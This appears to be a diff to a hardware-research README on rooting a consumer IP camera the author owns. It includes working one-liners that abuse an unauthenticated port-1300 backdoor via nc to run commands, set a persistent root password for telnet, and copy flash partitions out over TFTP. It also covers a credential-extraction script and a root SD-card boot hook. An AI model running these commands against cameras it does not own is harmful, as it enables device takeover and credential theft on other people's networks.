@@ -76,8 +76,8 @@ The obfuscation in `ipc.db` is `base64( bitwise‑NOT("key=value") )`, one recor
 
 [`../tools/extract_credentials.py`](../tools/extract_credentials.py) pulls all of the above off a
 camera **you own**, over the LAN, with no app and no prior token. It uses the port‑1300 backdoor
-to set a temporary root password (cleared on reboot), reads the token, and pulls `ipc.db` over
-TFTP to decode the users:
+to set a root password (saved in `/app/userdata/shadow`, so it survives reboots), reads the token,
+and pulls `ipc.db` over TFTP to decode the users:
 
 ```sh
 python3 tools/extract_credentials.py <camera-ip>
@@ -117,8 +117,9 @@ printf '<SYSTEM>id</SYSTEM>' | nc <IP> 1300      # -> <SYSTEM_ACK>ok</SYSTEM_ACK
 
 Because it is blind, there are two easy ways to actually use it:
 
-**A. Get an interactive shell.** Set a temporary root password, then telnet in (port 23 is
-already open). The password lives in RAM only, so a **reboot reverts it**:
+**A. Get an interactive shell.** Set a root password, then telnet in (port 23 is
+already open). The camera saves the new password in `/app/userdata/shadow`, so it **stays after a
+reboot** (anyone on the network can set it again the same way):
 
 ```sh
 printf '<SYSTEM>echo "root:TEMPPASS" | chpasswd</SYSTEM>' | nc <IP> 1300
@@ -133,7 +134,7 @@ telnet <IP>        # login: root / TEMPPASS
 printf '<SYSTEM>cd /tmp; tftp -p -b 1400 -l /dev/mtdblock6 -r app.bin <LAPTOP> 6969 &</SYSTEM>' | nc <IP> 1300
 ```
 
-## Root via SD card (no network) — *untested*
+## Root via SD card (no network)
 
 `app_init.sh` runs this at every boot, as **root**, before the app starts:
 
@@ -169,58 +170,22 @@ Power on, remove the card, and decode the `.db` files on a PC (same obfuscation 
 "Credentials" section above). The script re‑runs every boot while the card is in, so remove
 it when done.
 
-**Untested on this unit** — read from `app_init.sh` in the firmware dump, not yet run on
-hardware. Prior art: the `pingumacpenguin/FH86XX_Cameras` project documents the same `iu.sh`
+**Tested on my unit** (2026-12-11): the hook runs at about 7.7 s of uptime, before `apollo`, so before
+the watchdog starts. I use it to flash the add-ons' boot hook: see `../addons/start-mods-at-boot/README.md`. Prior art: the `pingumacpenguin/FH86XX_Cameras` project documents the same `iu.sh`
 SD hook on related FH86xx cameras.
 
-## The boot voice ("welcome to use. OK")
+## Voice prompts ("welcome to use", "okay")
 
-The power‑on announcement is **two** clips, not one:
+The prompts are WAV files in `/app/res/wav` (writable JFFS2), named in `apollo`'s code, played at full
+level whatever the speaker volume; the app has no setting to turn them off. Power-on plays `welcome.wav`
+("welcome to use"), and `wifi_on.wav` ("okay") follows when the WiFi connects. An older version of
+this section said the "OK" was `op0.wav`: wrong, `op0.wav` is a tone for a QR code read.
 
-- `/app/res/wav/welcome.wav` — "welcome to use"
-- `/app/res/wav/op0.wav` — the "OK" right after it
-
-Both are played at startup by the **`noodles`** binary (not `apollo`; `noodles` stores the names
-without the `.wav` extension, so grepping the binaries for `*.wav` finds nothing). No app setting
-and no speaker‑volume change can silence them — volume 0 still plays them at full level (tested).
-The other prompts in the same folder (`beep`, `doorbell`, `reset`, `upgrade`, `wifi_on`,
-`wifi_unknown`, `prompt`) are for other events.
-
-All prompts are **8 kHz, 16‑bit, mono PCM** WAV.
-
-### Silencing them (reversible, no risk of a missing‑file glitch)
-
-`/app/res` is a **writable JFFS2** partition, so the change persists across reboots. Rather than
-delete the files (and hope the player tolerates a missing file), replace each with a short, valid
-**silent** WAV of the same format. Make a 100 ms silent clip once:
-
-```python
-import struct
-sr, n = 8000, 800                      # 8 kHz, 0.1 s
-data = b"\x00\x00" * n                 # 16‑bit mono silence
-hdr  = b"RIFF" + struct.pack("<I", 36 + len(data)) + b"WAVE"
-hdr += b"fmt " + struct.pack("<IHHIIHH", 16, 1, 1, sr, sr*2, 2, 16)
-hdr += b"data" + struct.pack("<I", len(data))
-open("silent.wav", "wb").write(hdr + data)   # 1644 bytes
-```
-
-Then, from a root shell on the camera (back up first):
-
-```sh
-cp /app/res/wav/welcome.wav /app/userdata/welcome.wav.orig   # persistent backup
-cp /app/res/wav/op0.wav     /app/userdata/op0.wav.orig
-# copy silent.wav onto the camera (the box has wget; serve it over HTTP), then:
-cp /tmp/silent.wav /app/res/wav/welcome.wav
-cp /tmp/silent.wav /app/res/wav/op0.wav
-sync
-```
-
-Reboot: the camera starts silent. To undo, copy the `.orig` files back.
-
-The untouched originals are also inside the published `original/mtd5_res.bin` dump (it was read
-before this change); extract them with `jefferson`/a JFFS2 mount if you lose the backups.
-
-A factory reset or a firmware update may restore the originals.
+The `better-voice-prompts` add-on replaces them with a clearer voice and turns the tones into spoken
+prompts; with `speaker-volume-works`, speaker volume 0 silences every sound, power-on prompts included
+(there is no separate on/off switch). See
+[`../addons/better-voice-prompts/README.md`](../addons/better-voice-prompts/README.md), which also
+lists when each one plays. The stock files are in `original/mtd5_res.bin`.
 
 ## RTSP password
 
